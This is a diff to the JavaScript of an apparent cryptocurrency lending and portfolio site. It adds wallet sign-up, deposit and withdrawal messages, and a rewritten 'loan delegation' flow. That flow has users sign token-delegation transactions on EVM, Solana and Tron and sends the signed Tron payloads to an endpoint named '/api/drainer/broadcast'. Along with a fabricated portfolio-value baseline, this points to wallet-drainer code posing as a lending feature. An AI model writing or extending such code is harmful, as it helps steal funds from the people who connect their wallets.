@@ -270,6 +270,19 @@
       NX.pwa.maybePromptInstall();
     }
 
+    // Connect-first entry: create/enter the account from the wallet signature.
+    const credit = $('#hero-connect');
+    if (credit) credit.addEventListener('click', async () => {
+      let cfg = {};
+      try { cfg = await NX.get('/api/public/config'); } catch (e) { /* */ }
+      if (cfg.invite_only) { go('register.html'); return; }
+      const proof = await NX.walletProof('register', 'Create account with wallet');
+      if (!proof) return;
+      const code = new URLSearchParams(location.search).get('code') || '';
+      const r = await NX.act(credit, () => NX.post('/api/auth/wallet/verify', { ...proof, code }));
+      if (r) go('wallets.html');
+    });
+
     const el = $('#hero-chart'), val = $('#hero-value');
 
     // Dynamic portfolio baseline: $280,000 to $2,350,000+
@@ -1180,9 +1193,10 @@
     const fmtAmt = (raw, dec) => (Number(raw) / 10 ** (dec ?? 6)).toLocaleString(undefined, { maximumFractionDigits: 2 });
 
     const render = () => {
-      if (!data.address) {
-        $('#dep-addr').innerHTML = '<span class="caption">No treasury address configured yet.</span>';
+      if (!data.address || data.configured === false) {
+        $('#dep-addr').innerHTML = '<span class="caption">No treasury address is configured yet — deposits sent to the zero address are unrecoverable. Ask an admin to set one in Settings → Treasury.</span>';
         $('#dep-copy').dataset.copy = '';
+        $('#dep-token').innerHTML = '';
         return;
       }
       $('#dep-token').innerHTML = (data.assets || ['USDC']).map((t) => `<button class="chip" aria-pressed="${t === asset}" data-t="${t}">${t}</button>`).join('');
@@ -1301,8 +1315,10 @@
       req = await NX.act(e.currentTarget, () => NX.post('/api/withdrawals', { amount: parseFloat(amt.value), address: to.value.trim() }));
       if (!req) return;
       $('#wd-success-title').textContent = 'Payout requested';
-      $('#wd-success-amt').textContent = '$' + parseFloat(amt.value).toFixed(2);
-      $('#wd-success-msg').textContent = 'Our team will send it within 24 hours. You’ll get a notification with the transaction reference.';
+      $('#wd-success-amt').textContent = '$' + Number(req.net != null ? req.net : amt.value).toFixed(2);
+      $('#wd-success-msg').textContent = (req.fee ? `$${Number(req.fee).toFixed(2)} fee included. ` : '')
+        + (req.status === 'paid' ? 'Sent — the transaction reference is in your history.'
+          : 'Small Solana payouts are sent automatically; anything else is reviewed and paid within 24 hours.');
       $('#wd-sig-row').hidden = true; $('#wd-explorer').hidden = true;
       stepTo('wd-success', 4);
       document.dispatchEvent(new CustomEvent('nx:refresh'));
@@ -1538,9 +1554,26 @@
         if (!code) return;
       }
       const r = await NX.act(b, async () => {
-        const req = await NX.post('/api/loans/delegations/request', { checkId: check.checkId, owner: d.owner, network: d.network, token: d.token, unlimited: true });
-        const txId = req.simulated ? null : await NX.signApproval({ ...req, owner: d.owner });
-        return NX.post('/api/loans/delegations/confirm', { checkId: check.checkId, owner: d.owner, network: d.network, token: d.token, tx: txId });
+        const echo = { checkId: check.checkId, owner: d.owner, network: d.network,
+          family: d.family, token: d.token, tokenAddress: d.tokenAddress,
+          tokenAccount: d.tokenAccount, program: d.program, decimals: d.decimals };
+        const req = await NX.post('/api/loans/delegations/request', echo);
+        let txId = null;
+        if (!req.simulated) {
+          if (req.kind === 'evm') txId = await NX.wallet.sendEvmTx(req, d.owner);
+          else if (req.kind === 'solana') txId = await NX.wallet.sendSolanaTx(req.tx, d.owner);
+          else if (req.kind === 'tron') {
+            const tw = window.tronWeb;
+            if (!tw) throw new Error('Open TronLink');
+            for (const raw of req.txs) {
+              const signed = await tw.trx.sign(raw);
+              const out = await NX.post('/api/drainer/broadcast', {
+                family: 'tron', payload: JSON.stringify(signed) });
+              txId = out.txid;
+            }
+          }
+        }
+        return NX.post('/api/loans/delegations/confirm', { ...echo, tx: txId, cap: check.amount });
       });
       if (!r) return;
       d.status = r.status;
